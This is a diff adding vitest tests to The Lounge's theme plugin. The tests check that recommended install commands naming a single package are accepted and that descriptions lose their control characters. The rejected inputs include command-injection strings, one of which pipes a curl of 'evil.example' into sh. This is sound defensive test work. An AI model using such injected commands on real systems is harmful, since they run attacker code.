@@ -1,5 +1,9 @@
 import {expect} from "vitest";
-import themes, {parsePreview, parseStyles} from "../../../server/plugins/packages/themes";
+import themes, {
+	parsePreview,
+	parseRecommends,
+	parseStyles,
+} from "../../../server/plugins/packages/themes";
 
 describe("themes", function () {
 	it("lists the built-in themes first, in order, with their names, colours and styles", function () {
@@ -55,5 +59,34 @@ describe("themes", function () {
 		expect(parsePreview({side: "#121214"})).toBeUndefined();
 		expect(parsePreview([preview])).toBeUndefined();
 		expect(parsePreview({...preview, extra: "#000000"})).toEqual(preview);
+	});
+
+	it("takes a recommended install command only when it names one package", function () {
+		const install = (command: string) =>
+			parseRecommends([{name: "pkg", install: command}])[0].install;
+
+		for (const command of [
+			"thelounge install pkg",
+			"thelounge install @scope/pkg@1.2.0-rc.1",
+			"thelounge install github:owner/repo#v1.2.0",
+		]) {
+			expect(install(command)).toBe(command);
+		}
+
+		for (const command of [
+			"thelounge install pkg;curl$IFS'evil.example'|sh",
+			"thelounge install $(id)",
+			"thelounge install pkg&&id",
+			"thelounge install github:owner/repo#`id`",
+			"thelounge install --allow-server-code",
+			"thelounge install pkg --allow-server-code",
+		]) {
+			expect(install(command), command).toBeUndefined();
+		}
+	});
+
+	it("keeps control characters out of a recommendation's description", function () {
+		const [rec] = parseRecommends([{name: "pkg", description: "Nice\u001b[2K\r\nicons\u202e"}]);
+		expect(rec.description).toBe("Nice [2K icons");
 	});
 });
